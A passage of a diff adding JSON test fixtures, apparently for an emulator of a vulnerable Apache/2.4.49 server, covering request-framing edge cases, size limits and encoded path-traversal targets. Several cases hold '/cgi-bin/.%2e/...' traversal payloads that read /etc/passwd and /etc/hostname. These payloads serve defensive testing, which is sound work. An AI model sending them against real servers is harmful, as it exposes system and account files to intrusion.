+              "target_raw": "/cgi-bin/%252e%252e/%252e%252e/etc/passwd",
+              "method_raw": "GET",
+              "user_agent": "curl/8.5.0"
+            }
+          }
+        ]
+      },
+      "covers": {
+        "matchers": [],
+        "transitions": [],
+        "responses": [
+          "R-404"
+        ]
+      },
+      "fixture_sha256": "7111d32cb303b0bd31e6f4e8945143072f15d961d6d8a90faf2d0801ba86838f"
+    },
+    {
+      "id": "BD-004",
+      "kind": "boundaries",
+      "description": "Cadrage ambigu Content-Length + Transfer-Encoding : refusé sans interprétation (A-31), réponse neutre 400, input.error côté moteur.",
+      "request": {
+        "raw_b64": "UE9TVCAvY2dpLWJpbi8gSFRUUC8xLjENCkhvc3Q6IHdlYi1pbnRyYW5ldC0wMQ0KVXNlci1BZ2VudDogY3VybC84LjUuMA0KQ29udGVudC1MZW5ndGg6IDUNClRyYW5zZmVyLUVuY29kaW5nOiBjaHVua2VkDQoNCjANCg0K"
+      },
+      "expect": {
+        "response": {
+          "status": 400,
+          "body_contains": [
+            "<title>400 Bad Request</title>",
+            "Apache/2.4.49 (Unix)"
+          ]
+        },
+        "events": []
+      },
+      "covers": {
+        "matchers": [],
+        "transitions": [],
+        "responses": []
+      },
+      "fixture_sha256": "acd4f4493ea7f046f79a35193ae1261609b3de5fa807e583e0c67e0001a0ff48"
+    },
+    {
+      "id": "BD-005",
+      "kind": "boundaries",
+      "description": "Corps chunké refusé sans interprétation en 0.1 (A-31) : réponse neutre 501, input.error côté moteur, aucun événement de règle.",
+      "request": {
+        "raw_b64": "UE9TVCAvY2dpLWJpbi8gSFRUUC8xLjENCkhvc3Q6IHdlYi1pbnRyYW5ldC0wMQ0KVXNlci1BZ2VudDogY3VybC84LjUuMA0KVHJhbnNmZXItRW5jb2Rpbmc6IGNodW5rZWQNCg0KNQ0KaGVsbG8NCjANCg0K"
+      },
+      "expect": {
+        "response": {
+          "status": 501,
+          "body_contains": [
+            "<title>501 Not Implemented</title>",
+            "Apache/2.4.49 (Unix)"
+          ]
+        },
+        "events": []
+      },
+      "covers": {
+        "matchers": [],
+        "transitions": [],
+        "responses": []
+      },
+      "fixture_sha256": "87dd04344e918ef7b55e0514c6d373e45539b0d60761a76a2dd9ea7213e27a76"
+    },
+    {
+      "id": "BD-006",
+      "kind": "boundaries",
+      "description": "Codage de transfert non supporté (gzip) : réponse neutre 501, input.error côté moteur, aucun événement de règle.",
+      "request": {
+        "raw_b64": "UE9TVCAvY2dpLWJpbi8gSFRUUC8xLjENCkhvc3Q6IHdlYi1pbnRyYW5ldC0wMQ0KVXNlci1BZ2VudDogY3VybC84LjUuMA0KVHJhbnNmZXItRW5jb2Rpbmc6IGd6aXANCg0K"
+      },
+      "expect": {
+        "response": {
+          "status": 501,
+          "body_contains": [
+            "<title>501 Not Implemented</title>",
+            "Apache/2.4.49 (Unix)"
+          ]
+        },
+        "events": []
+      },
+      "covers": {
+        "matchers": [],
+        "transitions": [],
+        "responses": []
+      },
+      "fixture_sha256": "3f7a5b711a0841a89826e3d2b3064e5b0697b50b2f6559a19768a61cebdc7328"
+    },
+    {
+      "id": "BD-007",
+      "kind": "boundaries",
+      "description": "Cible de longueur exactement max_match_bytes (4096 octets) sous /cgi-bin/ sans traversée : acceptée, repli neutre 404.",
+      "request": {
+        "method": "GET",
+        "target": "/cgi-bin/aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa",
+        "http_version": "HTTP/1.1",
+        "headers": [
+          [
+            "Host",
+            "web-intranet-01"
+          ],
+          [
+            "User-Agent",
+            "boundary/1.0"
+          ]
+        ]
+      },
+      "expect": {
+        "response": {
+          "status": 404,
+          "body_contains": [
+            "<title>404 Not Found</title>",
+            "Apache/2.4.49 (Unix)"
+          ]
+        },
+        "events": [
+          {
+            "type": "wt.http.unmatched",
+            "count": 1,
+            "fields": {
+              "method_raw": "GET",
+              "user_agent": "boundary/1.0"
+            }
+          }
+        ]
+      },
+      "covers": {
+        "matchers": [],
+        "transitions": [],
+        "responses": [
+          "R-404"
+        ]
+      },
+      "fixture_sha256": "33d00aec27bb7776b4a5225e9b3ebd88c1e1a0c6f44fabb7d0fb727c737f1a0b"
+    },
+    {
+      "id": "BD-008",
+      "kind": "boundaries",
+      "description": "Cible de longueur max_match_bytes + 1 (4097 octets) : refus borné (limit_exceeded), réponse neutre 400, aucun événement de règle.",
+      "request": {
+        "method": "GET",
+        "target": "/cgi-bin/aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa",
+        "http_version": "HTTP/1.1",
+        "headers": [
+          [
+            "Host",
+            "web-intranet-01"
+          ],
+          [
+            "User-Agent",
+            "boundary/1.0"
+          ]
+        ]
+      },
+      "expect": {
+        "response": {
+          "status": 400,
+          "body_contains": [
+            "<title>400 Bad Request</title>",
+            "Apache/2.4.49 (Unix)"
+          ]
+        },
+        "events": []
+      },
+      "covers": {
+        "matchers": [],
+        "transitions": [],
+        "responses": []
+      },
+      "fixture_sha256": "9c4a12983e16052bab516d74b0e068a2bfde0e5b6e7bddac3f76891aecf87c2f"
+    },
+    {
+      "id": "BD-009",
+      "kind": "boundaries",
+      "description": "Nombre d'en-têtes max_header_count + 1 (65) : refus borné (limit_exceeded), réponse neutre 431, aucun événement de règle.",
+      "request": {
+        "method": "GET",
+        "target": "/cgi-bin/",
+        "http_version": "HTTP/1.1",
+        "headers": [
+          [
+            "Host",
+            "web-intranet-01"
+          ],
+          [
+            "User-Agent",
+            "boundary/1.0"
+          ],
+          [
+            "X-Pad-01",
+            "p"
+          ],
+          [
+            "X-Pad-02",
+            "p"
+          ],
+          [
+            "X-Pad-03",
+            "p"
+          ],
+          [
+            "X-Pad-04",
+            "p"
+          ],
+          [
+            "X-Pad-05",
+            "p"
+          ],
+          [
+            "X-Pad-06",
+            "p"
+          ],
+          [
+            "X-Pad-07",
+            "p"
+          ],
+          [
+            "X-Pad-08",
+            "p"
+          ],
+          [
+            "X-Pad-09",
+            "p"
+          ],
+          [
+            "X-Pad-10",
+            "p"
+          ],
+          [
+            "X-Pad-11",
+            "p"
+          ],
+          [
+            "X-Pad-12",
+            "p"
+          ],
+          [
+            "X-Pad-13",
+            "p"
+          ],
+          [
+            "X-Pad-14",
+            "p"
+          ],
+          [
+            "X-Pad-15",
+            "p"
+          ],
+          [
+            "X-Pad-16",
+            "p"
+          ],
+          [
+            "X-Pad-17",
+            "p"
+          ],
+          [
+            "X-Pad-18",
+            "p"
+          ],
+          [
+            "X-Pad-19",
+            "p"
+          ],
+          [
+            "X-Pad-20",
+            "p"
+          ],
+          [
+            "X-Pad-21",
+            "p"
+          ],
+          [
+            "X-Pad-22",
+            "p"
+          ],
+          [
+            "X-Pad-23",
+            "p"
+          ],
+          [
+            "X-Pad-24",
+            "p"
+          ],
+          [
+            "X-Pad-25",
+            "p"
+          ],
+          [
+            "X-Pad-26",
+            "p"
+          ],
+          [
+            "X-Pad-27",
+            "p"
+          ],
+          [
+            "X-Pad-28",
+            "p"
+          ],
+          [
+            "X-Pad-29",
+            "p"
+          ],
+          [
+            "X-Pad-30",
+            "p"
+          ],
+          [
+            "X-Pad-31",
+            "p"
+          ],
+          [
+            "X-Pad-32",
+            "p"
+          ],
+          [
+            "X-Pad-33",
+            "p"
+          ],
+          [
+            "X-Pad-34",
+            "p"
+          ],
+          [
+            "X-Pad-35",
+            "p"
+          ],
+          [
+            "X-Pad-36",
+            "p"
+          ],
+          [
+            "X-Pad-37",
+            "p"
+          ],
+          [
+            "X-Pad-38",
+            "p"
+          ],
+          [
+            "X-Pad-39",
+            "p"
+          ],
+          [
+            "X-Pad-40",
+            "p"
+          ],
+          [
+            "X-Pad-41",
+            "p"
+          ],
+          [
+            "X-Pad-42",
+            "p"
+          ],
+          [
+            "X-Pad-43",
+            "p"
+          ],
+          [
+            "X-Pad-44",
+            "p"
+          ],
+          [
+            "X-Pad-45",
+            "p"
+          ],
+          [
+            "X-Pad-46",
+            "p"
+          ],
+          [
+            "X-Pad-47",
+            "p"
+          ],
+          [
+            "X-Pad-48",
+            "p"
+          ],
+          [
+            "X-Pad-49",
+            "p"
+          ],
+          [
+            "X-Pad-50",
+            "p"
+          ],
+          [
+            "X-Pad-51",
+            "p"
+          ],
+          [
+            "X-Pad-52",
+            "p"
+          ],
+          [
+            "X-Pad-53",
+            "p"
+          ],
+          [
+            "X-Pad-54",
+            "p"
+          ],
+          [
+            "X-Pad-55",
+            "p"
+          ],
+          [
+            "X-Pad-56",
+            "p"
+          ],
+          [
+            "X-Pad-57",
+            "p"
+          ],
+          [
+            "X-Pad-58",
+            "p"
+          ],
+          [
+            "X-Pad-59",
+            "p"
+          ],
+          [
+            "X-Pad-60",
+            "p"
+          ],
+          [
+            "X-Pad-61",
+            "p"
+          ],
+          [
+            "X-Pad-62",
+            "p"
+          ],
+          [
+            "X-Pad-63",
+            "p"
+          ]
+        ]
+      },
+      "expect": {
+        "response": {
+          "status": 431,
+          "body_contains": [
+            "<title>431 Request Header Fields Too Large</title>",
+            "Apache/2.4.49 (Unix)"
+          ]
+        },
+        "events": []
+      },
+      "covers": {
+        "matchers": [],
+        "transitions": [],
+        "responses": []
+      },
+      "fixture_sha256": "ef99e0645a2e2a06070bbfded02135371f227856dc9ea4cf5b9014057d1256ba"
+    },
+    {
+      "id": "BD-010",
+      "kind": "boundaries",
+      "description": "Remontée encodée restant dans /cgi-bin/ (/cgi-bin/a/%2e%2e/b) : la normalisation ne sort pas du préfixe, repli neutre.",
+      "request": {
+        "method": "GET",
+        "target": "/cgi-bin/a/%2e%2e/b",
+        "http_version": "HTTP/1.1",
+        "headers": [
+          [
+            "Host",
+            "web-intranet-01"
+          ],
+          [
+            "User-Agent",
+            "curl/8.5.0"
+          ]
+        ]
+      },
+      "expect": {
+        "response": {
+          "status": 404,
+          "body_contains": [
+            "<title>404 Not Found</title>",
+            "Apache/2.4.49 (Unix)"
+          ]
+        },
+        "events": [
+          {
+            "type": "wt.http.unmatched",
+            "count": 1,
+            "fields": {
+              "target_raw": "/cgi-bin/a/%2e%2e/b",
+              "method_raw": "GET",
+              "user_agent": "curl/8.5.0"
+            }
+          }
+        ]
+      },
+      "covers": {
+        "matchers": [],
+        "transitions": [],
+        "responses": [
+          "R-404"
+        ]
+      },
+      "fixture_sha256": "3d2c1f92f9199a79be4f6583549c1fb009f3c28bc0e5e996f2413029500c24be"
+    },
+    {
+      "id": "BD-011",
+      "kind": "boundaries",
+      "description": "Hexadécimal majuscule (%2E) sous /cgi-bin/ : variante de casse acceptée par le matcher, lecture de /etc/hostname.",
+      "request": {
+        "method": "GET",
+        "target": "/cgi-bin/.%2E/.%2E/.%2E/.%2E/etc/hostname",
+        "http_version": "HTTP/1.1",
+        "headers": [
+          [
+            "Host",
+            "web-intranet-01"
+          ],
+          [
+            "User-Agent",
+            "curl/8.5.0"
+          ]
+        ]
+      },
+      "expect": {
+        "response": {
+          "status": 200,
+          "headers_contain": [
+            [
+              "Server",
+              "Apache/2.4.49 (Unix)"
+            ],
+            [
+              "Content-Type",
+              "text/plain"
+            ]
+          ],
+          "body_equals": "web-intranet-01\n"
+        },
+        "events": [
+          {
+            "type": "wt.http.path_traversal",
+            "count": 1,
+            "fields": {
+              "target_raw": "/cgi-bin/.%2E/.%2E/.%2E/.%2E/etc/hostname",
+              "resolved_path": "/etc/hostname",
+              "method_raw": "GET"
+            }
+          }
+        ]
+      },
+      "covers": {
+        "matchers": [
+          "traversal_escape"
+        ],
+        "transitions": [
+          "T-001"
+        ],
+        "responses": [
+          "R-FILE-READ"
+        ]
+      },
+      "fixture_sha256": "78a672ea97b766707680dceba945075e97c798041a88642e3ca5e37b46b85ce5"
+    },
+    {
+      "id": "BD-012",
+      "kind": "boundaries",
+      "description": "Segment Unicode (%c3%a9) annulé par une remontée encodée : normalisation RFC 3986, lecture de /etc/passwd.",
+      "request": {
+        "method": "GET",
+        "target": "/cgi-bin/.%2e/.%2e/.%2e/.%2e/%c3%a9/../etc/passwd",
+        "http_version": "HTTP/1.1",
+        "headers": [
+          [
+            "Host",
+            "web-intranet-01"
+          ],
+          [
+            "User-Agent",
+            "curl/8.5.0"
+          ]
+        ]
+      },
+      "expect": {
+        "response": {
+          "status": 200,
+          "headers_contain": [
+            [
+              "Server",
+              "Apache/2.4.49 (Unix)"
+            ],
+            [
+              "Content-Type",
+              "text/plain"
+            ]
+          ],
+          "body_contains": [
+            "root:x:0:0:root:/root:/bin/bash"
+          ]
+        },
+        "events": [
+          {
+            "type": "wt.http.path_traversal",
+            "count": 1,
+            "fields": {
+              "target_raw": "/cgi-bin/.%2e/.%2e/.%2e/.%2e/%c3%a9/../etc/passwd",
+              "resolved_path": "/etc/passwd",
+              "method_raw": "GET"
+            }
+          }
+        ]
+      },
+      "covers": {
+        "matchers": [
+          "traversal_escape"
+        ],
+        "transitions": [
+          "T-001"
+        ],
+        "responses": [
+          "R-FILE-READ"
+        ]
+      },
+      "fixture_sha256": "2eb0ca1e16293ac71f22462cacae88ff30bff643d707e2f57383d218ec84300e"
+    },
+    {
+      "id": "BD-013",
+      "kind": "boundaries",
+      "description": "Chaîne de requête présente sur la cible de traversée : la cible exclut la requête (séparation au premier ?), lecture de /etc/passwd.",
+      "request": {
+        "method": "GET",
+        "target": "/cgi-bin/.%2e/.%2e/.%2e/.%2e/etc/passwd?x=1",
+        "http_version": "HTTP/1.1",
+        "headers": [
+          [
+            "Host",
+            "web-intranet-01"
+          ],
+          [
+            "User-Agent",
+            "curl/8.5.0"
+          ]
+        ]
+      },
+      "expect": {
+        "response": {
+          "status": 200,
+          "headers_contain": [
+            [
+              "Server",
+              "Apache/2.4.49 (Unix)"
+            ],
+            [
+              "Content-Type",
